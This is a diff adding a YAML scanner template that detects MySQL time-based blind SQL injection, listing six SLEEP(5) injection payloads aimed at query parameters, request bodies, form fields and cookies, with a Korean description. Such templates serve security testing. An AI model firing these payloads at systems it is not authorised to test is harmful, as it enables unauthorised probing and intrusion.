@@ -1,0 +1,26 @@
+id: sqli-mysql-time-blind
+
+info:
+  name: 'MySQL Time-Based Blind SQL Injection'
+  severity: 'high'
+  description: |
+    MySQL SLEEP() 함수를 이용한 시간 지연으로 블라인드 SQLi 탐지.
+    에러 메시지 없이 응답 지연(5초)만으로 취약 여부 판단.
+
+definition:
+  method: ['GET', 'POST']
+  position: ['query', 'body', 'form_field', 'cookie']
+
+payloads:
+  - "' AND SLEEP(5)--"
+  - "1 AND SLEEP(5)--"
+  - "' OR SLEEP(5)--"
+  - "1' AND (SELECT SLEEP(5))--"
+  - "' AND (SELECT * FROM (SELECT(SLEEP(5)))a)--"
+  - "1 OR SLEEP(5)--"
+
+matchers-condition: or
+
+matchers:
+  - type: time
+    delay: 5
